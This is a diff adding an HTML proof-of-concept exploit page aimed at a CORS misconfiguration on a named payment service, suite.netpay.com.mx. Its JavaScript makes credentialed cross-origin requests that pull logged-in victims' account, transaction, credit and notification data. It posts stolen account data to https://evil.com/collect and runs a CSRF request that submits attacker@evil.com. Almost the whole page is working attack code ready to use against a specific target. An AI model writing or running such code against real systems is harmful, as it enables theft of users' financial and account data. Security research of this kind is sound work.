@@ -1,9 +1,168 @@
+<!DOCTYPE html>
 <html>
 <head>
-  <link rel="pingback" href="https://netpay.mx/xmlrpc.php" />
+    <title>NetPay CORS Exploit - PoC</title>
+    <style>
+        body { font-family: monospace; background: #1a1a1a; color: #0f0; padding: 20px; }
+        h1 { color: #ff0000; }
+        button { background: #333; color: #0f0; border: 1px solid #0f0; padding: 10px 20px; margin: 5px; cursor: pointer; }
+        button:hover { background: #0f0; color: #000; }
+        #output { background: #000; padding: 10px; margin-top: 20px; white-space: pre-wrap; max-height: 400px; overflow-y: auto; border: 1px solid #0f0; }
+        .critical { color: #ff0000; font-weight: bold; }
+        .warning { color: #ffff00; }
+    </style>
 </head>
 <body>
-  <p>SSRF PoC</p>
-  <a href="https://netpay.mx/netpay-link/">NetPay Link</a>
+    <h1 class="critical">NetPay Business Console - CORS Exploit PoC</h1>
+    <p class="warning">TARGET: suite.netpay.com.mx</p>
+    <p>Vulnerability: CORS reflects ANY Origin with credentials: true</p>
+    
+    <h3>Attack Options:</h3>
+    <button onclick="stealAccount()">1. Steal Account Info</button>
+    <button onclick="stealTransactions()">2. Steal Transaction Data</button>
+    <button onclick="csrfAction()">3. CSRF - Send Contact Email</button>
+    <button onclick="fullRecon()">4. Full Reconnaissance</button>
+    <button onclick="checkCors()">5. Verify CORS Config</button>
+    
+    <div id="output">Ready to attack...</div>
+
+    <script>
+    const TARGET = 'https://suite.netpay.com.mx';
+    const ATTACKER = 'https://evil.com';
+    const output = document.getElementById('output');
+
+    function log(msg) {
+        output.textContent += '\n' + new Date().toISOString() + ' - ' + msg;
+        output.scrollTop = output.scrollHeight;
+    }
+
+    function checkCors() {
+        log('Checking CORS configuration...');
+        
+        const endpoints = [
+            '/npm-api/v1/configurations/send-contact-email',
+            '/npm-api/v1/accounts/my-account',
+            '/reports-api/v1/transactions/get-transactions-sums'
+        ];
+
+        endpoints.forEach(ep => {
+            fetch(TARGET + ep, {
+                method: 'POST',
+                credentials: 'include',
+                headers: {'Content-Type': 'application/json'},
+                body: '{}'
+            })
+            .then(r => {
+                log(`[${r.status}] ${ep} - CORS allowed!`);
+                return r.json();
+            })
+            .then(data => log(`Response: ${JSON.stringify(data).substring(0, 200)}`))
+            .catch(e => log(`Error: ${e.message}`));
+        });
+    }
+
+    function stealAccount() {
+        log('Attempting to steal account information...');
+        
+        fetch(TARGET + '/npm-api/v1/accounts/my-account', {
+            credentials: 'include'
+        })
+        .then(r => r.json())
+        .then(data => {
+            log('ACCOUNT DATA STOLEN:');
+            log(JSON.stringify(data, null, 2));
+            
+            // Send to attacker server
+            fetch(ATTACKER + '/collect', {
+                method: 'POST',
+                body: JSON.stringify({type: 'account', data: data})
+            });
+        })
+        .catch(e => log(`Error: ${e.message}`));
+    }
+
+    function stealTransactions() {
+        log('Attempting to steal transaction data...');
+        
+        fetch(TARGET + '/reports-api/v1/transactions/get-transactions-sums', {
+            method: 'POST',
+            credentials: 'include',
+            headers: {'Content-Type': 'application/json'},
+            body: '{}'
+        })
+        .then(r => r.json())
+        .then(data => {
+            log('TRANSACTION DATA STOLEN:');
+            log(JSON.stringify(data, null, 2));
+        })
+        .catch(e => log(`Error: ${e.message}`));
+    }
+
+    function csrfAction() {
+        log('Performing CSRF attack...');
+        
+        fetch(TARGET + '/npm-api/v1/configurations/send-contact-email', {
+            method: 'POST',
+            credentials: 'include',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                product: 'E-commerce',
+                name: 'XSS Payload',
+                contactEmail: 'attacker@evil.com',
+                message: 'CSRF test from malicious site',
+                phone: '1234567890'
+            })
+        })
+        .then(r => {
+            log(`CSRF Result: ${r.status}`);
+            return r.json();
+        })
+        .then(data => log(`Response: ${JSON.stringify(data)}`))
+        .catch(e => log(`Error: ${e.message}`));
+    }
+
+    function fullRecon() {
+        log('=== FULL RECONNAISSANCE ===');
+        
+        // Check multiple endpoints
+        const endpoints = [
+            {url: '/npm-api/v1/accounts/my-account', method: 'GET'},
+            {url: '/npm-api/v1/configurations/get-notifications', method: 'GET'},
+            {url: '/reports-api/v1/transactions/get-transactions-sums', method: 'POST'},
+            {url: '/reports-api/v1/credits/get-credits', method: 'GET'},
+            {url: '/npm-api/v1/auth/validate-store', method: 'POST'}
+        ];
+
+        let completed = 0;
+        endpoints.forEach(ep => {
+            fetch(TARGET + ep.url, {
+                method: ep.method,
+                credentials: 'include',
+                headers: {'Content-Type': 'application/json'},
+                body: ep.method === 'POST' ? '{}' : undefined
+            })
+            .then(r => {
+                log(`[${r.status}] ${ep.method} ${ep.url}`);
+                return r.text();
+            })
+            .then(text => {
+                if(text.length > 0) {
+                    log(`Response: ${text.substring(0, 200)}`);
+                }
+                completed++;
+                if(completed === endpoints.length) {
+                    log('=== RECONNAISSANCE COMPLETE ===');
+                }
+            })
+            .catch(e => {
+                log(`Error on ${ep.url}: ${e.message}`);
+                completed++;
+            });
+        });
+    }
+
+    log('PoC loaded. Click buttons to test different attack vectors.');
+    log('Note: Victim must be logged in for attacks to work.');
+    </script>
 </body>
 </html>
